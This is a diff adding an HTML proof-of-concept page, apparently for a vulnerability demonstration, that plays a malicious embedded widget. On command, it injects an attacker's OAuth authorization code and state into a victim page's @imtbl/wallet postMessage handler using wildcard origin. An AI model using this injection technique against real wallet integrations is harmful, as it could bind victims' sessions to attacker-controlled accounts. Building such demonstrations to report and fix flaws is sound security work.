@@ -1,0 +1,44 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <title>3rd-party widget (the malicious actor)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 8px; font-size: 12px; background: #ffe; }
+    .pill { display:inline-block; padding:2px 6px; border-radius:10px; background:#fcc; }
+    pre  { background: #111; color: #f88; padding:6px; border-radius:4px; font-size: 11px; }
+  </style>
+</head>
+<body>
+  <strong>Malicious 3rd-party widget</strong>
+  <span class="pill">origin: <span id="origin"></span></span>
+  <p>Embedded in the victim's top-level page. I can call <code>parent.postMessage</code> to talk to the victim's <code>@imtbl/wallet</code> handler.</p>
+  <pre id="log"></pre>
+
+  <script>
+    const log = (m) => {
+      const d = document.createElement("div");
+      d.textContent = `[${new Date().toISOString()}] ${m}`;
+      document.getElementById("log").appendChild(d);
+    };
+    document.getElementById("origin").textContent = location.origin;
+    log("widget loaded — waiting for command");
+
+    // The "valid" code an attacker would have obtained by completing the OAuth
+    // flow against their own Passport account.
+    const ATTACKER_CODE = "ATTACKER_AUTH_CODE_xyz789";
+
+    window.addEventListener("message", (event) => {
+      if (event.data && event.data.cmd === "attack") {
+        const state = event.data.state || "ATTACKER_RANDOM_STATE";
+        log(`firing parent.postMessage with code=${ATTACKER_CODE}, state=${state.slice(0,20)}...`);
+        // Cross-origin postMessage to PARENT (the victim).
+        parent.postMessage(
+          { code: ATTACKER_CODE, state, eventType: "anything" },
+          "*"
+        );
+      }
+    });
+  </script>
+</body>
+</html>
